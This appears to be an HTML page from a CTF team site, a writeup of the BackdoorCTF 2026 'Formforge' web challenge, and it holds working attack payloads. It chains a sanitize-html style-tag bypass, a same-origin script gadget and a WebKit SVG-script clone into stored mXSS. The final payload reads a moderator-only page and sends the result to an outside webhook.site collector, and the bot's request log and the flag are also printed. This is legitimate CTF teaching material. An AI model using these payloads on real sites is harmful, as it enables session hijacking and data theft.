@@ -1,0 +1,283 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8" />
+<meta name="viewport" content="width=device-width, initial-scale=1.0" />
+<title>Formforge · BackdoorCTF 2026 writeup · NxT_CTFs</title>
+<meta name="description" content="A form builder sanitizes input and later re-renders it into a different namespace, so a stored mXSS payload executes in the admin bot's session and submits the flag." />
+<meta name="color-scheme" content="light dark" />
+<link rel="icon" href="../images/brand/logo-96.webp" type="image/webp" />
+<link rel="canonical" href="https://happycppd.github.io/NxTWebsite/writeups/formforge.html">
+<meta property="og:site_name" content="NxT_CTFs">
+<meta property="og:type" content="website">
+<meta property="og:title" content="Formforge · BackdoorCTF 2026 writeup · NxT_CTFs">
+<meta property="og:description" content="A form builder sanitizes input and later re-renders it into a different namespace, so a stored mXSS payload executes in the admin bot's session and submits the flag.">
+<meta property="og:url" content="https://happycppd.github.io/NxTWebsite/writeups/formforge.html">
+<meta property="og:image" content="https://happycppd.github.io/NxTWebsite/images/brand/logo-v2.png">
+<meta name="twitter:card" content="summary_large_image">
+<link rel="preload" href="../fonts/atkinson-next-400-latin.woff2" as="font" type="font/woff2" crossorigin />
+<link rel="stylesheet" href="../css/fonts.css?v=aff0b62d" />
+<link rel="stylesheet" href="../css/base.css?v=5cd8b2cd" />
+<link rel="stylesheet" href="../css/components.css?v=9facc322" />
+<link rel="stylesheet" href="../css/pages.css?v=6cd80d54" />
+<script>document.documentElement.classList.add('js');</script>
+
+</head>
+<body>
+<a class="skip" href="#main">Skip to content</a>
+
+<header class="top">
+  <div class="wrap">
+    <a class="brand" href="../index.html"><img src="../images/brand/logo-96.webp" alt="" width="34" height="34" />NxT_CTFs</a>
+    <nav aria-label="Main">
+      <ul>
+        <li><a href="../writeups.html" aria-current="page">Writeups</a></li>
+        <li><a href="../events/index.html">Events</a></li>
+        <li><a href="../index.html#team">Team</a></li>
+      </ul>
+    </nav>
+  </div>
+</header>
+
+<main class="page-main" id="main">
+  <div class="wrap">
+  <nav class="crumbs" aria-label="Breadcrumb"><a href="../writeups.html">Writeups</a><span aria-hidden="true">&nbsp;/&nbsp;</span><a href="../events/backdoorctf-2026.html">BackdoorCTF 2026</a><span aria-hidden="true">&nbsp;/&nbsp;</span><span>Formforge</span></nav>
+  <div class="wu" id="wu" data-level="hints" style="margin-top:20px">
+    <article class="wu-main">
+      <header class="wu-head">
+        <h1>Formforge</h1>
+        <p class="wu-deck">Stored mXSS through a form builder's sanitizer</p>
+        <dl class="facts">
+          <div><dt>Event</dt><dd><a href="../events/backdoorctf-2026.html">BackdoorCTF 2026</a></dd></div>
+          <div><dt>Category</dt><dd>Web</dd></div>
+          
+          
+        </dl>
+        
+      </header>
+
+      <section class="tldr" id="tldr" aria-labelledby="tldr-h" data-spoil="solution">
+        <h2 class="sech" id="tldr-h">TL;DR</h2>
+        <p>A form builder sanitizes input and later re-renders it into a different namespace, so a stored mXSS payload executes in the admin bot's session and submits the flag.</p>
+      </section>
+
+      <div class="locked" id="wuLock" hidden><span>The walkthrough is hidden in challenge mode.</span><button class="btn btn-ghost btn-sm" type="button">Show the walkthrough</button></div>
+
+      <section id="path" data-spoil="solution">
+        <div class="path-h"><h2 class="sech">Attack path</h2><p class="muted small">Follow the route from first look to the flag. Select a stop to jump to that section.</p></div>
+        <ol class="route route-h" style="--n:5">
+          <li><a class="stop" href="#challenge-summary" data-state="next"><svg class="hx" viewBox="0 0 58 58" aria-hidden="true"><polygon class="bg" points="29,3 52,16 52,42 29,55 6,42 6,16"/><polygon class="lo" points="29,3 6,16 6,42 29,55"/><polygon class="hi" points="29,3 52,16 52,42 29,55"/><polygon class="edge" points="29,3 52,16 52,42 29,55 6,42 6,16"/><text x="29" y="36" text-anchor="middle">1</text></svg><span class="lbl">Challenge summary</span></a></li>
+          <li><a class="stop" href="#chain" data-state="next"><svg class="hx" viewBox="0 0 58 58" aria-hidden="true"><polygon class="bg" points="29,3 52,16 52,42 29,55 6,42 6,16"/><polygon class="lo" points="29,3 6,16 6,42 29,55"/><polygon class="hi" points="29,3 52,16 52,42 29,55"/><polygon class="edge" points="29,3 52,16 52,42 29,55 6,42 6,16"/><text x="29" y="36" text-anchor="middle">2</text></svg><span class="lbl">Chain</span></a></li>
+          <li><a class="stop" href="#proof-from-the-live-target" data-state="next"><svg class="hx" viewBox="0 0 58 58" aria-hidden="true"><polygon class="bg" points="29,3 52,16 52,42 29,55 6,42 6,16"/><polygon class="lo" points="29,3 6,16 6,42 29,55"/><polygon class="hi" points="29,3 52,16 52,42 29,55"/><polygon class="edge" points="29,3 52,16 52,42 29,55 6,42 6,16"/><text x="29" y="36" text-anchor="middle">3</text></svg><span class="lbl">Proof (from the live target)</span></a></li>
+          <li><a class="stop" href="#notes-dead-ends" data-state="next"><svg class="hx" viewBox="0 0 58 58" aria-hidden="true"><polygon class="bg" points="29,3 52,16 52,42 29,55 6,42 6,16"/><polygon class="lo" points="29,3 6,16 6,42 29,55"/><polygon class="hi" points="29,3 52,16 52,42 29,55"/><polygon class="edge" points="29,3 52,16 52,42 29,55 6,42 6,16"/><text x="29" y="36" text-anchor="middle">4</text></svg><span class="lbl">Notes / dead ends</span></a></li>
+          <li><a class="stop" href="#screenshots" data-state="next"><svg class="hx" viewBox="0 0 58 58" aria-hidden="true"><polygon class="bg" points="29,3 52,16 52,42 29,55 6,42 6,16"/><polygon class="lo" points="29,3 6,16 6,42 29,55"/><polygon class="hi" points="29,3 52,16 52,42 29,55"/><polygon class="edge" points="29,3 52,16 52,42 29,55 6,42 6,16"/><text x="29" y="36" text-anchor="middle">5</text></svg><span class="lbl">Screenshots</span></a></li>
+        </ol>
+      </section>
+
+      <div class="prose" id="wuBody" data-spoil="solution">
+<p>Target: <code>http://136.71.2.216:6011/</code></p>
+<h2 id="challenge-summary"><a class="wu-anchor" href="#challenge-summary" aria-hidden="true">#</a>Challenge summary</h2>
+<p>FormForge is an Express app where you design HTML markup, it is sanitized, and a
+moderator (bot) opens the resulting <code>/forms/&lt;id&gt;</code> page in Playwright <strong>WebKit</strong>
+(Safari 27.2) with an <code>ff_mod</code> cookie. The page is served with:</p>
+<figure class="wu-code wu-code-output" data-lines="2">
+      <figcaption>
+        
+        <span class="wu-code-lang">output</span>
+        <button type="button" class="wu-copy" data-copy="#code-1" aria-label="Copy code">Copy</button>
+      </figcaption>
+      <pre id="code-1"><code class="language-text">default-src 'none'; script-src 'self'; connect-src 'self'; img-src 'self';
+style-src 'self'; base-uri 'none'; frame-src 'none'; child-src 'none'</code></pre>
+      
+    </figure><p>Goal: run JS in the moderator&#39;s session and read <code>GET /moderator/export</code>
+(moderator-only, returns the FLAG).</p>
+<p>Relevant source (<code>app/</code>):</p>
+<ul>
+<li><code>lib/sanitize.js</code> — <code>sanitize-html@2.17.5</code>, <code>allowedTags: [... &#39;style&#39;]</code>,
+<code>allowedAttributes: {}</code>, <code>allowVulnerableTags: true</code>.</li>
+<li><code>static/js/preview.js</code> — reads the sanitized markup from
+<code>&lt;script id=&quot;form-data&quot;&gt;</code>, does <code>tpl.innerHTML = ...</code>, strips only
+<code>svg &gt; script</code>, then <code>el.innerHTML = tpl.innerHTML</code>, then <code>sweep()</code> removes
+<code>iframe,frame,object,embed,frameset,portal</code>.</li>
+<li><code>server.js</code> — <code>GET /static/js/telemetry.js?page=</code> builds
+<code>var __page=&quot;${page}&quot;</code> with only <code>&quot;</code> → <code>\&quot;</code> escaping (breakable);
+<code>GET /formforge.test/moderator/export</code> returns the flag if <code>ff_mod</code> matches.</li>
+</ul>
+<h2 id="chain"><a class="wu-anchor" href="#chain" aria-hidden="true">#</a>Chain</h2>
+<h3 id="1-sanitize-html-2175-raw-text-style-bypass-cve-2026-63670-class"><a class="wu-anchor" href="#1-sanitize-html-2175-raw-text-style-bypass-cve-2026-63670-class" aria-hidden="true">#</a>1. sanitize-html 2.17.5 raw-text <code>&lt;/style/&gt;</code> bypass (CVE-2026-63670 class)</h3>
+<p><code>sanitize-html</code> treats <code>style</code> as a raw-text tag, passes its text through
+unescaped, and htmlparser2 does <strong>not</strong> close the tag on <code>&lt;/style/&gt;</code> (a literal
+solidus end tag). It emits the trailing <code>&lt;/style&gt;</code> at EOF. The browser, however,
+DOES honor <code>&lt;/style/&gt;</code> as a closing tag, so everything after it is parsed as
+HTML with <strong>all tags and attributes intact</strong> — the sanitizer never filters it.</p>
+<p>Verified locally:</p>
+<figure class="wu-code wu-code-output" data-lines="2">
+      <figcaption>
+        
+        <span class="wu-code-lang">output</span>
+        <button type="button" class="wu-copy" data-copy="#code-2" aria-label="Copy code">Copy</button>
+      </figcaption>
+      <pre id="code-2"><code class="language-text">IN : &lt;style&gt;&lt;/style/&gt;&lt;img src=x onerror=alert(1)&gt;
+OUT: &lt;style&gt;&lt;/style/&gt;&lt;img src=x onerror=alert(1)&gt;&lt;/style&gt;</code></pre>
+      
+    </figure><p>So we have arbitrary HTML (and attributes) injection.</p>
+<h3 id="2-csp-no-inline-script-but-same-origin-script-gadgets-exist"><a class="wu-anchor" href="#2-csp-no-inline-script-but-same-origin-script-gadgets-exist" aria-hidden="true">#</a>2. CSP: no inline script, but same-origin script gadgets exist</h3>
+<p><code>script-src &#39;self&#39;</code> blocks inline handlers/scripts and external origins.
+The app ships two same-origin JS endpoints; <code>telemetry.js</code> is exploitable:</p>
+<figure class="wu-code" data-lines="3">
+      <figcaption>
+        
+        <span class="wu-code-lang">js</span>
+        <button type="button" class="wu-copy" data-copy="#code-3" aria-label="Copy code">Copy</button>
+      </figcaption>
+      <pre id="code-3"><code class="language-js"><span class="wu-line" data-line="1"><span class="wu-ln">1</span><span class="wu-lc"><span class="hljs-comment">// server.js</span></span></span>
+<span class="wu-line" data-line="2"><span class="wu-ln">2</span><span class="wu-lc"><span class="hljs-keyword">const</span> page = <span class="hljs-title class_">String</span>(req.<span class="hljs-property">query</span>.<span class="hljs-property">page</span> || <span class="hljs-string">&#x27;&#x27;</span>).<span class="hljs-title function_">replace</span>(<span class="hljs-regexp">/&quot;/g</span>, <span class="hljs-string">&#x27;\\&quot;&#x27;</span>);</span></span>
+<span class="wu-line" data-line="3"><span class="wu-ln">3</span><span class="wu-lc">res.<span class="hljs-title function_">send</span>(<span class="hljs-string">`var __page=&quot;<span class="hljs-subst">${page}</span>&quot;; ...`</span>);</span></span></code></pre>
+      
+    </figure><p>Send <code>page</code> = <code>\&quot;;fetch(&#39;/moderator/export&#39;)...//</code> → the server turns <code>&quot;</code> into
+<code>\&quot;</code>, yielding <code>var __page=&quot;\\&quot;;fetch(...)//&quot;;</code> where <code>\\</code> is a literal
+backslash, <code>&quot;</code> closes the string, and the rest is live JS. Because the script
+is loaded from <code>/static/js/telemetry.js</code> it satisfies <code>script-src &#39;self&#39;</code>, and
+<code>fetch(&#39;/moderator/export&#39;)</code> satisfies <code>connect-src &#39;self&#39;</code>.</p>
+<h3 id="3-getting-a-script-src-to-execute-from-innerhtml"><a class="wu-anchor" href="#3-getting-a-script-src-to-execute-from-innerhtml" aria-hidden="true">#</a>3. Getting a <code>&lt;script src&gt;</code> to execute from <code>innerHTML</code></h3>
+<p><code>innerHTML</code> normally marks HTML <code>&lt;script&gt;</code> elements &quot;already started&quot;, so they
+never run. But in <strong>WebKit</strong> (Safari 27.2) a script created in the <strong>SVG
+namespace</strong> is not marked &quot;already started&quot;, and the new
+<code>&lt;selectedcontent&gt;</code> element clones the selected <code>&lt;option&gt;</code>&#39;s children with the
+<code>cloneNode(true)</code> algorithm — the cloned SVG script then executes.
+(Masato Kinugawa, PortSwigger, Nov 2026: &quot;Achieving the impossible: XSS in
+innerHTML without equals&quot;.)</p>
+<p><code>preview.js</code> strips only <code>svg &gt; script</code>, so nesting one level under <code>&lt;g&gt;</code>
+evades the strip while keeping the SVG namespace:</p>
+<figure class="wu-code wu-code-output" data-lines="1">
+      <figcaption>
+        
+        <span class="wu-code-lang">html</span>
+        <button type="button" class="wu-copy" data-copy="#code-4" aria-label="Copy code">Copy</button>
+      </figcaption>
+      <pre id="code-4"><code class="language-html">&lt;style&gt;&lt;/style/&gt;&lt;select&gt;&lt;selectedcontent&gt;&lt;/selectedcontent&gt;&lt;option&gt;&lt;svg&gt;&lt;g&gt;&lt;script href=&quot;/static/js/telemetry.js?page=...&quot;&gt;&lt;/script&gt;&lt;/g&gt;&lt;/svg&gt;&lt;/option&gt;&lt;/select&gt;</code></pre>
+      
+    </figure><p>Note: SVG script uses <code>href=</code> (not <code>src=</code>), and <code>&lt;select&gt;&lt;selectedcontent&gt;</code> is
+what triggers the clone/execute.</p>
+<h3 id="4-final-payload"><a class="wu-anchor" href="#4-final-payload" aria-hidden="true">#</a>4. Final payload</h3>
+<p><code>page</code> (URL-encoded in the href):</p>
+<figure class="wu-code wu-code-output" data-lines="1">
+      <figcaption>
+        
+        <span class="wu-code-lang">output</span>
+        <button type="button" class="wu-copy" data-copy="#code-5" aria-label="Copy code">Copy</button>
+      </figcaption>
+      <pre id="code-5"><code class="language-text">\&quot;;fetch('/moderator/export').then(r=&gt;r.text()).then(t=&gt;{location.href='https://webhook.site/&lt;token&gt;/?f='+encodeURIComponent(t)})//</code></pre>
+      
+    </figure><p>Full markup posted as <code>markup</code> to <code>POST /api/forms</code>, then
+<code>POST /forms/&lt;id&gt;/report</code> to queue it for the moderator bot.</p>
+<p>Form id used: <code>f9f4ddbda515</code></p>
+<h2 id="proof-from-the-live-target"><a class="wu-anchor" href="#proof-from-the-live-target" aria-hidden="true">#</a>Proof (from the live target)</h2>
+<p>The bot (WebKit / Safari 27.2, <code>Referer: http://formforge.test:3000/</code>,
+IP <code>136.71.2.216</code>) fetched <code>/moderator/export</code> with its <code>ff_mod</code> cookie and
+navigated to the webhook:</p>
+<figure class="wu-code wu-code-output" data-lines="5">
+      <figcaption>
+        
+        <span class="wu-code-lang">output</span>
+        <button type="button" class="wu-copy" data-copy="#code-6" aria-label="Copy code">Copy</button>
+      </figcaption>
+      <pre id="code-6"><code class="language-text">2026-12-19 21:20:37 GET
+https://webhook.site/&lt;token&gt;/?f=flag%7Bf0rmf0rge_s3l3ct3dc0nt3nt_mXSS%7D
+IP 136.71.2.216  UA: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7)
+   AppleWebKit/605.1.15 (KHTML, like Gecko) Version/27.2 Safari/605.1.15
+Referer: http://formforge.test:3000/</code></pre>
+      
+    </figure><p>URL-decoded: <code>flag{…}</code></p>
+<h2 id="notes-dead-ends"><a class="wu-anchor" href="#notes-dead-ends" aria-hidden="true">#</a>Notes / dead ends</h2>
+<ul>
+<li><code>flag.txt</code> inside <code>handout/</code> (<code>local_test_placeholder</code>) is a decoy.</li>
+<li>The nested <code>&lt;svg&gt;&lt;g&gt;&lt;script&gt;</code> variant <em>without</em> <code>&lt;selectedcontent&gt;</code> does not
+execute; the clone via <code>&lt;selectedcontent&gt;</code> is required.</li>
+<li><code>src=</code> on the SVG script does not work; <code>href=</code> does.</li>
+<li><code>iframe/object/embed</code> are removed synchronously by <code>sweep()</code>, so they are not
+usable (and <code>frame-src &#39;none&#39;</code> anyway).</li>
+<li>CSP <code>connect-src &#39;self&#39;</code> blocks <code>fetch</code> to an external collector, so the
+exfil uses top-level <code>location=</code> navigation, which CSP does not restrict.</li>
+</ul>
+<h2 id="screenshots"><a class="wu-anchor" href="#screenshots" aria-hidden="true">#</a>Screenshots</h2>
+<p><img src="../images/writeups/backdoorctf-2026-formforge-1.png" alt="Formforge PoC 1: poc_08" loading="lazy"></p>
+
+      </div>
+
+      <section class="flagbox" id="flag-sec" aria-labelledby="flag-h">
+        <h2 class="sech" id="flag-h">Flag</h2>
+        <p class="muted small">Hidden until you ask for it, so reading the writeup does not spoil the answer.</p>
+        <div class="flagrow">
+          <button class="btn btn-primary" type="button" id="reveal">Reveal flag</button>
+          <code class="flagval" id="flagval" hidden>flag{f0rmf0rge_s3l3ct3dc0nt3nt_mXSS}</code>
+          <button class="btn btn-ghost" type="button" id="copy" hidden>Copy flag</button>
+        </div>
+        <details class="flag-fallback"><summary>Show the flag</summary><code class="flagval">flag{f0rmf0rge_s3l3ct3dc0nt3nt_mXSS}</code></details>
+      </section>
+
+      <section class="related" aria-labelledby="rel-h">
+          <h2 class="sech" id="rel-h">Related writeups</h2>
+          <div class="frame"><ul class="wlist">
+            <li><a href="ironvault.html"><span class="wt">ironvault</span><span class="ws">Transfer-Encoding desync between a vibe.d proxy and incusd</span><span class="wb">One framing disagreement between two HTTP parsers. The vibe.d proxy blocks /1.0 paths but never inspects the body; a chunked request whose Transfer-Encoding reads CHUNKED is decoded by vibe.d yet forwarded verbatim to incusd, smuggling a second request that reaches the forbidden Incus API and the vault.</span><span class="wm">Web, bi0sCTF 2026</span></a></li>
+            <li><a href="kumir-behind-the-wall.html"><span class="wt">KuMir Behind the Wall</span><span class="ws">SSRF through an avatar URL</span><span class="wb">Forum breadcrumbs point at an internal checker API. The avatar URL field fetches server-side, so a wrong answer submitted through it makes the checker report the expected answer, which is the flag.</span><span class="wm">Web, SolarCTF 2026</span></a></li>
+            <li><a href="voltbay.html"><span class="wt">VoltBay</span><span class="ws">a divide-by-zero discount on a 100,000 CR core</span><span class="wb">A resonance-ratio calculation divides by (power minus damping); zeroing that denominator triggers a ZERO_POINT state that wipes the Sovereign core's cost, and a 25 CR accessory lands the checkout at exactly 0.00 CR.</span><span class="wm">Web, RedReaper Qualification 2026</span></a></li>
+          </ul></div>
+        </section>
+      <nav class="pn" aria-label="More from BackdoorCTF 2026">
+          <a href="drinks.html"><span>Previous</span><b>Drinks</b></a>
+          <a href="up-to-date.html"><span>Next</span><b>Up to Date</b></a>
+        </nav>
+    </article>
+
+    <aside class="rail" aria-label="Writeup tools">
+      <div class="rail-box spoil-box">
+        <fieldset class="spoil">
+          <legend>How much to show</legend>
+          <div class="seg">
+            <label><input type="radio" name="lvl" value="none">None</label>
+            <label><input type="radio" name="lvl" value="hints" checked>Hints</label>
+            <label><input type="radio" name="lvl" value="all">Everything</label>
+          </div>
+          <p class="meta" id="lvlHelp" aria-live="polite"></p>
+        </fieldset>
+      </div>
+      <nav class="rail-box tocbox" aria-labelledby="toc-h">
+        <h2 id="toc-h">On this page</h2>
+        <ul class="toc">
+            <li><a href="#tldr">TL;DR</a></li>
+            <li><a href="#challenge-summary">Challenge summary</a></li>
+            <li><a href="#chain">Chain</a></li>
+            <li><a href="#proof-from-the-live-target">Proof (from the live target)</a></li>
+            <li><a href="#notes-dead-ends">Notes / dead ends</a></li>
+            <li><a href="#screenshots">Screenshots</a></li>
+            <li><a href="#flag-sec">Flag</a></li>
+          </ul>
+      </nav>
+    </aside>
+  </div>
+  </div>
+</main>
+
+<footer class="foot">
+  <div class="wrap">
+    <div>
+      <a href="../index.html" class="foot-brand"><img src="../images/brand/logo-96.webp" alt="" width="28" height="28" />NxT_CTFs</a>
+      <p>A team built around curiosity, persistence, and the occasional 3am breakthrough.</p>
+    </div>
+    <div class="foot-links">
+      <a href="https://discord.gg/AnmfSNMvS" target="_blank" rel="noopener noreferrer">Discord</a>
+      <a href="https://github.com/HappyCPPD/NxT-s-Team-Library" target="_blank" rel="noopener noreferrer">GitHub</a>
+      <a href="https://ctftime.org/team/442864" target="_blank" rel="noopener noreferrer">CTFtime</a>
+    </div>
+    <div class="foot-bottom">
+      <span>&copy; 2026 NxT_CTFs. Break things. Capture flags.</span>
+      
+    </div>
+  </div>
+</footer>
+
+<script src="../js/script.js?v=e6b95de2" defer></script>
+<script src="../js/writeup.js?v=6e543b59" defer></script>
+</body>
+</html>
